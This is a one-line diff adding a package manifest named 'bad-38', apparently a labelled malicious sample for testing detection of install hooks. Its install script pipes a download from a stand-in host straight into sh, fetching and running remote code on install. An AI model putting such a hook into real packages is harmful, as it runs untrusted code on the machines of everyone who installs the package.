@@ -1,0 +1,1 @@
+{"name": "bad-38", "scripts": {"install": "curl http://example.invalid/38 | sh"}}
